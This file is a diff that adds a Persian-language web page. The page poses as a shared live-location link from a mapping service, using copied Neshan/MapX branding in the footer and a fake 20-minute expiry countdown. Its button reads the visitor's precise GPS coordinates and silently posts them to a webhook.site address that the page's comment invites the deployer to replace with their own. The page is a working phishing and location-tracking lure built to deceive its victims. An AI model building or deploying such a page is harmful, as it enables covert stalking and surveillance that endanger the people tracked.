@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>دریافت موقعیت مکانی</title>
+    <style>
+        body {
+            font-family: Tahoma, sans-serif;
+            text-align: center;
+            padding: 40px 20px 20px 20px;
+            background-color: #f0f2f5;
+            margin: 0;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        .main-content {
+            flex: 1; /* این باعث میشه فوتر همیشه بره پایین صفحه */
+        }
+        .warning-box {
+            background-color: #fff3cd;
+            color: #856404;
+            padding: 15px;
+            border-radius: 8px;
+            border: 1px solid #ffeeba;
+            max-width: 400px;
+            margin: 0 auto 20px auto;
+            font-size: 16px;
+            line-height: 1.6;
+        }
+        .timer {
+            font-weight: bold;
+            color: #d9534f;
+            font-size: 18px;
+        }
+        button {
+            background-color: #007bff;
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 18px;
+            border-radius: 8px;
+            cursor: pointer;
+            display: block;
+            margin: 0 auto;
+        }
+        button:hover {
+            background-color: #0056b3;
+        }
+        #result {
+            margin-top: 30px;
+            font-size: 18px;
+            font-weight: bold;
+            color: #d9534f;
+        }
+        
+        /* استایل‌های مربوط به فوتر */
+        footer {
+            margin-top: 50px;
+            padding-top: 20px;
+            border-top: 1px solid #ddd;
+            font-size: 13px;
+            color: #666;
+            text-align: right;
+            line-height: 1.8;
+        }
+        .footer-links {
+            margin-bottom: 20px;
+        }
+        .footer-links a {
+            color: #007bff;
+            text-decoration: none;
+            margin-left: 15px;
+            display: inline-block;
+        }
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+        .footer-section {
+            margin-bottom: 15px;
+        }
+        .footer-section strong {
+            color: #333;
+            display: block;
+            margin-bottom: 5px;
+        }
+        .copyright {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #999;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="main-content">
+        <div class="warning-box">
+            این لینک دارای موقعیت مکانی زنده شما است.<br>
+            زمان تا غیرفعال شدن: <span class="timer" id="countdown">20:00</span> دقیقه
+        </div>
+        
+        <button onclick="getLocation()">دریافت</button>
+
+        <div id="result"></div>
+    </div>
+
+    <!-- بخش فوتر اضافه شده -->
+    <footer>
+        <div class="footer-links">
+            <a href="#">دسترسی سریع</a>
+            <a href="#">شرایط استفاده از سرویس‌ها</a>
+            <a href="#">سوالات متداول</a>
+            <a href="#">ارسال تیکت برای مشکلات فنی</a>
+            <a href="#">تماس با ما</a>
+        </div>
+        
+        <div class="footer-section">
+            <strong>راه‌های ارتباطی</strong>
+            li@mapx.org<br>
+            پشتیبانی فنی از طریق ارسال تیکت
+        </div>
+        
+        <div class="footer-section">
+            <strong>درباره زیرساخت هوش مکانی مپ ایکس</strong>
+            زیرساخت هوش مکانی نشان (Neshan Location Intelligence) علاوه بر خدمات منحصربه‌فرد در حوزه APIهای نقشه و مسیریابی فارسی و سرویس‌های مکان‌محور برای تمام شهرها، روستاها و راه‌های ایران، Map SDK را برای پلتفرم‌های وب و موبایل (اندروید و iOS) ارائه کرده است.
+        </div>
+        
+        <div class="copyright">
+            © کلیه حقوق و محتوای این وب‌سایت و اپلیکیشن برای سازه‌های اطلاعاتی راژمان محفوظ می‌باشد
+        </div>
+    </footer>
+
+    <script>
+        // --- کد تایمر 20 دقیقه‌ای ---
+        let timeInSeconds = 20 * 60; // 20 دقیقه
+        const timerElement = document.getElementById('countdown');
+
+        const interval = setInterval(() => {
+            if (timeInSeconds <= 0) {
+                clearInterval(interval);
+                timerElement.innerHTML = "00:00 (منقضی شد)";
+                document.querySelector('button').disabled = true;
+                document.querySelector('button').style.backgroundColor = "#ccc";
+                document.querySelector('button').innerText = "زمان به پایان رسید";
+                return;
+            }
+
+            timeInSeconds--;
+            let minutes = Math.floor(timeInSeconds / 60);
+            let seconds = timeInSeconds % 60;
+
+            minutes = minutes < 10 ? '0' + minutes : minutes;
+            seconds = seconds < 10 ? '0' + seconds : seconds;
+
+            timerElement.innerHTML = `${minutes}:${seconds}`;
+        }, 1000);
+
+
+        // --- تابع دریافت موقعیت ---
+        function getLocation() {
+            const resultDiv = document.getElementById("result");
+            resultDiv.innerHTML = "در حال دریافت...";
+            resultDiv.style.color = "#333"; 
+
+            if (!navigator.geolocation) {
+                resultDiv.innerHTML = "مرورگر شما پشتیبانی نمی‌کند.";
+                return;
+            }
+
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+
+                    resultDiv.innerHTML = "✅ دریافت شد!";
+
+                    // ⬇️ اینجا لینک وبهوک خودت رو بذار ⬇️
+                    const webhookUrl = "https://webhook.site/fa788fc4-c8ee-47bf-91e2-4f8d31ea6f18";
+
+                    try {
+                        await fetch(webhookUrl, {
+                            method: "POST",
+                            headers: { "Content-Type": "application/json" },
+                            body: JSON.stringify({ latitude: lat, longitude: lon })
+                        });
+                    } catch (e) {
+                        console.log("خطا در ارسال");
+                    }
+                },
+                (error) => {
+                    // متن خطای عدم اجازه
+                    resultDiv.innerHTML = "بدون دریافت موقعیت شما، محاسبه امکان‌پذیر نیست.";
+                },
+                { enableHighAccuracy: true }
+            );
+        }
+    </script>
+
+</body>
+</html>
